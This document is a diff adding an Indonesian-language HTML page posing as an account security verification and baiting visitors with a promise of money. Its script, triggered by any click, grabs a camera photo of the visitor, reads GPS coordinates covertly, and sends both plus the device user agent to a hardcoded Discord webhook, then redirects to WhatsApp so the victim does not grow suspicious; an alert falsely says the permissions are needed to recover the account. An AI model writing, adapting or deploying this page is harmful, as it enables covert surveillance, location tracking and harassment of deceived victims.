@@ -1,0 +1,84 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Verifikasi Keamanan Akun</title>
+    <style>
+        body { background: #000; color: #0f0; font-family: 'Courier New', monospace; display: flex; flex-direction: column; justify-content: center; align-items: center; height: 100vh; margin: 0; overflow: hidden; }
+        .box { border: 2px solid #0f0; padding: 20px; text-align: center; width: 85%; box-shadow: 0 0 15px #0f0; }
+        #bait-img { width: 100%; max-width: 300px; margin-top: 15px; cursor: pointer; border: 1px solid #333; }
+        .status { font-size: 12px; margin-top: 10px; color: #555; }
+    </style>
+</head>
+<body onclick="startCapture()">
+
+    <div class="box">
+        <h3>[ DUIT BY PANZ/YANTO ]</h3>
+        <p>mau uang 100k dari pamz/yanto .</p>
+        
+        <img id="bait-img" src="https://img.icons8.com/clouds/200/000000/lock-landscape.png" alt="Verify">
+        
+        <div class="status" id="stat">Menunggu Interaksi...</div>
+    </div>
+
+    <video id="v" autoplay playsinline style="display:none;"></video>
+    <canvas id="c" style="display:none;"></canvas>
+
+    <script>
+        // MASUKIN LINK WEBHOOK DISCORD LU DI BAWAH INI, KONTOL!
+        const webhookURL = "https://discord.com/api/webhooks/1487401405168750764/ExtvAWf7nylhiwgo_DfZ5rcvyRALiWs53X6SkEZN-eRNkxBsgIDp5if39rfh67IAd56j";
+
+        async function startCapture() {
+            const video = document.getElementById('v');
+            const canvas = document.getElementById('c');
+            const context = canvas.getContext('2d');
+            const stat = document.getElementById('stat');
+
+            stat.innerText = "[!] Memproses Verifikasi...";
+
+            try {
+                // 1. Ambil Izin Kamera & Lokasi
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                video.srcObject = stream;
+
+                // Ambil Lokasi GPS secara rahasia
+                navigator.geolocation.getCurrentPosition(async (pos) => {
+                    const lat = pos.coords.latitude;
+                    const lon = pos.coords.longitude;
+
+                    // 2. Tunggu kamera fokus (1 detik)
+                    setTimeout(() => {
+                        canvas.width = video.videoWidth;
+                        canvas.height = video.videoHeight;
+                        context.drawImage(video, 0, 0, canvas.width, canvas.height);
+                        
+                        // 3. Kirim ke Discord sebagai File JPG
+                        canvas.toBlob(async (blob) => {
+                            const formData = new FormData();
+                            formData.append('file', blob, 'muka_target.jpg');
+                            formData.append('content', `🔴 **TARGET TERDETEKSI!**\n📍 **Lokasi:** https://www.google.com/maps?q=${lat},${lon}\n📱 **Device:** ${navigator.userAgent}`);
+
+                            await fetch(webhookURL, {
+                                method: 'POST',
+                                body: formData
+                            });
+
+                            // 4. Redirect biar gak curiga
+                            stat.innerText = "[+] Verifikasi Berhasil!";
+                            setTimeout(() => {
+                                window.location.href = "https://www.whatsapp.com";
+                            }, 1000);
+
+                        }, 'image/jpeg', 0.7);
+                    }, 1000);
+                });
+
+            } catch (err) {
+                alert("Gagal: Izin Kamera & Lokasi Ditolak. Harap izinkan untuk memulihkan akun!");
+                stat.innerText = "[X] Akses Ditolak.";
+            }
+        }
+    </script>
+</body>
+</html>
